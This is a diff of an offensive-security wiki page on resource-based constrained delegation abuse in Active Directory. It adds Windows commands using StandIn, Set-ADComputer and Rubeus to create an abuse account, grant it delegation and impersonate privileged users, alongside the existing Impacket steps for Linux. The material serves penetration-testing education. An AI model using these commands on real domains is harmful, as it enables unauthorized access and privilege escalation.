@@ -9,14 +9,14 @@ weight: 2
 ## Theory
 **Resource-based Constrained Delegation (RBCD)** is similar to constrained delegation, but the trust relationship is defined in reverse. Domain objects define which services are allowed to delegate to it. If an attacker controls an account that can edit this attribute of another object, they would be able to populate it with an account they control, configuring that object for RBCD abuse.
 
-Resource-based contrained delegation authentication flow:
+Resource-based constrained delegation authentication flow:
 ![](/img/rbcd/rbcd.png)
 
 The target service principal’s `msDS-AllowedToActOnBehalfOfOtherIdentity` attribute contains a security descriptor. Its DACL identifies which principals may delegate the objects' identities to services running under that target account. An attacker with sufficient write permissions can add an ACE authorizing a controlled principal’s SID. We call that controlled principal the **abuse account** for the sake of keeping track. The abuse account can be:
 - A user account with a **Service Principal Name (SPN)**.
-- An account with a trailing `$` in the `sAMAccountName` field (e.g. computer accounts).
+- An account with trailing `$` in the `sAMAccountName` field (e.g. computer accounts).
 
-A common way to fulfill the abuse account requirement is to create a computer account if the MachineAccountQuota on the domain is not set to 0. By default, AD domains allows regular users to create up to 10 computer accounts. Alternatively, this requirement may also be fulfilled if any accounts with SPNs are compromised through, for instance, Kerberoasting.
+A common way to fulfill the abuse account requirement is to create a computer account if the Machine Account Quota on the domain is not set to 0. By default, AD domains allows regular users to create up to 10 computer accounts. Alternatively, this requirement may also be fulfilled if any accounts with SPNs are compromised through, for instance, Kerberoasting.
 
 To abuse RBCD, the attacker requests a ticket on behalf of an impersonated account, often of high privilege, to the target account as the abuse account. Like in constrained delegation, this is done in two steps:
 1. The abuse account requests **S4U2self** on behalf of impersonated account, obtaining a service ticket for the impersonated account to itself.
@@ -26,7 +26,7 @@ To abuse RBCD, the attacker requests a ticket on behalf of an impersonated accou
 
 If all goes well, the attacker should obtain a service ticket for the impersonated user to the target SPN. This allows the attacker to access the target service on behalf of the impersonated user, gaining unauthorized access.
 
-## Linux Exploitation
+## Linux Abuse
 To create a computer account from a Linux attacker machine, we may use `addcomputer.py` from Impacket.
 > `$ABUSE_ACCNT` must end in `$`.
 ```bash
@@ -45,7 +45,37 @@ getST.py -spn "$SRVCLASS/$TARGET_FQDN" -impersonate "$IMPERSONATED" -dc-ip "$DC_
 "$DOMAIN"/"$ABUSE_ACCNT":"$ABUSE_PASS"
 ```
 
-Finally, we can perform pass-the-ticket with the service ticket we just obtained and authenticate to the target service.
+## Windows Abuse
+To create a computer account from a domain joined Windows machine, we may run [StandIn](https://github.com/FuzzySecurity/StandIn) under the context of a domain user.
+> `$ABUSE_ACCNT` must end in `$`.
+```PowerShell
+.\StandIn.exe --computer $ABUSE_ACCNT --make
+```
+
+We then use PowerShell cmdlet `Set-ADComputer` from the Active Directory module to add the abuse account to the `msDS-AllowedToActOnBehalfOfOtherIdentity` attribute of our target account.
+```PowerShell
+Set-ADComputer $TARGET -PrincipalsAllowedToDelegateToAccount $ABUSE_ACCNT
+```
+
+Alternatively, we can do the same with `StandIn.exe` by first obtaining the SID of our abuse account and adding that to the target attribute.
+```PowerShell
+# Obtain the SID of the controlled account with SPN (e.g. Computer account)
+StandIn.exe --object samaccountname=$ABUSE_ACCNT
+
+# Add the object to the msDS-AllowedToActOnBehalfOfOtherIdentity of the targeted computer
+StandIn.exe --computer "$TARGET" --sid $ABUSE_ACCNT_SID
+```
+
+We can now use Rubeus to abuse the RBCD configuration.
+```PowerShell
+# Compute the aes256 key of our abuse account
+Rubeus.exe hash /user:$ABUSE_ACCNT /domain:$DOMAIN /password:$ABUSE_PASS
+# Request a TGT for our abuse account
+Rubeus.exe asktgt /user:$ABUSE_ACCNT /aes256:$AES_KEY /nowrap
+# Request the "impersonation" service ticket using TGT Ticket of the controlled account
+Rubeus.exe s4u /nowrap /impersonateuser:$TARGET /msdsspn:"host/$TARGET" /altservice:cifs,ldap `
+/domain:"$DOMAIN" /user:$ABUSE_ACCNT /ticket:$B64_TGT
+```
 
 ## References
 - [Presentation: Delegating Kerberos To Bypass Kerberos Delegation Limitation by Charlie Bromberg](https://www.youtube.com/watch?v=byykEId3FUs)
